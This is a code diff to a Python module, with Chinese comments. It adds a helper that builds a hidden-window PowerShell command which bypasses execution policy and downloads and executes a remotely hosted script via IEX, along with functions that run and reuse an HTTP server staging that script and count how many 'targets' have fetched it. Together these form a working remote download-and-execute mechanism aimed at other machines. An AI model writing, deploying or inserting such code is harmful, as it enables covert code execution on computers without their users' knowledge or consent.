@@ -9,6 +9,71 @@ from http.server import BaseHTTPRequestHandler, ThreadingHTTPServer
 from threading import Event, Thread, Timer
 from time import monotonic, sleep
 
+__all__ = [
+    "HostedHttpServer",
+    "ScriptHttpServer",
+    "get_hosted_server",
+    "powershell_download_command",
+    "wait_for_hosted_server",
+]
+
+
+def powershell_download_command(url):
+    """生成让目标取回并执行托管脚本的单条 PowerShell 命令。
+
+    Args:
+        url: 脚本下载地址。
+
+    Returns:
+        str: 隐藏窗口运行 PowerShell 并立即执行脚本文本的命令。
+    """
+    return (
+        "powershell -w hidden -ExecutionPolicy Bypass -c "
+        "\"IEX((New-Object Net.WebClient).DownloadString('%s'))\"" % url
+    )
+
+
+def get_hosted_server(registry, lock, match, factory):
+    """返回注册表里仍在运行且匹配的服务，没有就新建并启动。
+
+    旧服务保留到自身超时关闭，避免创建新服务时让上一批目标取不到脚本。
+
+    Args:
+        registry: 保存托管服务的列表。
+        lock: 保护列表的锁。
+        match: 接收候选服务并判断是否可复用的回调。
+        factory: 新建服务的工厂，返回尚未启动的服务。
+
+    Returns:
+        HostedHttpServer: 可用的已启动服务。
+    """
+    with lock:
+        registry[:] = [item for item in registry if not item.closed]
+        for item in registry:
+            if match(item):
+                return item
+        server = factory()
+        server.start()
+        registry.append(server)
+        return server
+
+
+def wait_for_hosted_server(registry, lock, timeout, expected=1):
+    """等待注册表里最近启动且仍在运行的服务被目标取走。
+
+    Args:
+        registry: 保存托管服务的列表。
+        lock: 保护列表的锁。
+        timeout: 最长等待秒数。
+        expected: 需要取走脚本的不同目标数量。
+
+    Returns:
+        bool: 目标已取走脚本时为 True；没有可用服务或超时时为 False。
+    """
+    with lock:
+        server = next((item for item in reversed(registry) if not item.closed), None)
+    return server is not None and server.wait(timeout, expected)
+
 
 class _RequestHandler(BaseHTTPRequestHandler):
     """把请求转给 ``HostedHttpServer.handle``；访问日志不写标准错误。"""
@@ -116,10 +181,12 @@ class HostedHttpServer:
 
 
 class ScriptHttpServer(HostedHttpServer):
-    """只在构造时指定的路径上回同一份脚本文本，目标取走后置位 ``served``。
+    """托管同一份脚本文本，目标取走后置位 ``served``。
 
-    优先使用 ``NeoJiYuTrainerNet`` 的原生脚本服务；旧版 DLL 没有该导出时
-    退回 Python 的 ``HostedHttpServer``。
+    ``path`` 非空时只响应完全匹配该路径（忽略查询串）的请求，空串才接受
+    任意路径；Python 回退实现的匹配规则与原生服务一致。优先使用
+    ``NeoJiYuTrainerNet`` 的原生脚本服务；旧版 DLL 没有该导出时退回 Python
+    的 ``HostedHttpServer``。
     """
 
     def __init__(self, host, body, path, ttl=None):
@@ -178,7 +245,11 @@ class ScriptHttpServer(HostedHttpServer):
         return super().start()
 
     def handle(self, request):
-        """返回脚本文本并记一次“已被取走”。"""
+        """校验请求路径后返回脚本文本并记一次“已被取走”。
+
+        ``self.path`` 为空时任何路径都返回脚本，否则去掉查询串后必须与
+        ``self.path`` 完全相等，不匹配返回 404。
+        """
         request_path = request.path.split("?", 1)[0]
         if self.path and request_path != self.path:
             request.send_error(404)
